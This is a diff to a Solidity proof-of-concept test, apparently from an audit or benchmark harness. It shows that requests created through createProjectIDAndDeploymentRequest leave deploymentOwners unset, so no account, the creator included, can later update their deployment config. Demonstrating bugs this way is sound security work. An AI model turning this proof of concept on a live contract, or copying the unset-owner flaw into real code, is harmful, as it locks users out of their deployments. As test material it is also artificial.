@@ -3,56 +3,69 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_293_L10_r1 is ExhibitHarness {
-    address internal userA;
-    address internal attackerB;
-    bytes32 internal constant P1 = keccak256("project-one");
-    bytes32 internal constant P2 = keccak256("project-two");
-    string internal constant PROPOSAL = "proposal";
-    string internal constant URL = "https://example.com";
+    address internal constant USER_A = address(0xA11CE);
+    address internal constant USER_B = address(0xB0B);
 
-    function exploit() internal override {
-        userA = vm.addr(0xA11CE1);
-        attackerB = vm.addr(0xB0B);
-        _attacker(attackerB);
-        _impact("token_decimals", 18);
-
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
         blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
-
-        (bytes32 p1, bytes32 r1) = _createOwnedRequest();
-        (bytes32 p2, bytes32 r2) = _createVulnerableRequest();
-
-        bytes memory data1 = abi.encodeWithSelector(
-            blueprint.updateWorkerDeploymentConfig.selector, address(mockToken), p1, r1, "config-one"
-        );
-        vm.prank(userA);
-        bool okBefore = _probe("updateConfig", address(blueprint), data1);
-        assertTrue(okBefore, "baseline update should succeed");
-
-        // attacker B picks up the vulnerable request (state-changing call between probes)
-        vm.prank(attackerB);
-        blueprint.submitDeploymentRequest(p2, r2);
-
-        bytes memory data2 = abi.encodeWithSelector(
-            blueprint.updateWorkerDeploymentConfig.selector, address(mockToken), p2, r2, "config-two"
-        );
-        vm.prank(userA);
-        bool okAfter = _probe("updateConfig", address(blueprint), data2);
-        assertFalse(okAfter, "creator update should fail because deploymentOwners is unset");
     }
 
-    function _createOwnedRequest() private returns (bytes32 projectId, bytes32 requestID) {
-        projectId = P1;
-        vm.prank(userA);
-        requestID = blueprint.createAgentWithToken(projectId, PROPOSAL, address(0), URL, address(mockToken));
-        vm.prank(attackerB);
-        blueprint.submitDeploymentRequest(projectId, requestID);
+    function _createOwnedRequest(bytes32 pid) private returns (bytes32 reqId) {
+        vm.prank(USER_A);
+        blueprint.createAgentWithToken(pid, "proposal", address(0), "url", address(mockToken));
+        reqId = blueprint.getLatestDeploymentRequestID(USER_A);
+        vm.prank(USER_B);
+        blueprint.submitDeploymentRequest(pid, reqId);
     }
 
-    function _createVulnerableRequest() private returns (bytes32 projectId, bytes32 requestID) {
-        projectId = P2;
-        vm.prank(userA);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(projectId, PROPOSAL, URL);
+    function _createDirectRequest(bytes32 pid) private returns (bytes32 reqId) {
+        vm.prank(USER_A);
+        blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "url");
+        reqId = blueprint.getLatestDeploymentRequestID(USER_A);
+        vm.prank(USER_B);
+        blueprint.submitDeploymentRequest(pid, reqId);
+    }
+
+    function _updateCall(bytes32 pid, bytes32 reqId, string memory cfg) private view returns (bytes memory) {
+        return abi.encodeWithSignature(
+            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
+            address(mockToken),
+            pid,
+            reqId,
+            cfg
+        );
+    }
+
+    function exploit() internal override {
+        _victim(USER_A);
+        _attacker(USER_B);
+        _protocol(address(blueprint));
+        _impact("token_decimals", 18);
+
+        _setupPayment();
+
+        // Control: request created via createAgentWithToken records deploymentOwners.
+        bytes32 pid1 = keccak256("project1");
+        bytes32 req1 = _createOwnedRequest(pid1);
+
+        vm.prank(USER_A);
+        bool okBefore = _probe("updateConfig", address(blueprint), _updateCall(pid1, req1, "newconfig1"));
+        assertTrue(okBefore, "before probe should succeed");
+
+        // Buggy path: direct request leaves deploymentOwners unset.
+        bytes32 pid2 = keccak256("project2");
+        bytes32 req2 = _createDirectRequest(pid2);
+
+        // Creator A cannot update.
+        vm.prank(USER_A);
+        bool okAfterA = _probe("updateConfig", address(blueprint), _updateCall(pid2, req2, "newconfig2"));
+        assertFalse(okAfterA, "creator should be blocked from updating direct request");
+
+        // Second account B also cannot update.
+        vm.prank(USER_B);
+        bool okAfterB = _probe("updateConfigB", address(blueprint), _updateCall(pid2, req2, "newconfig3"));
+        assertFalse(okAfterB, "no account should be able to update when deploymentOwners unset");
     }
 }
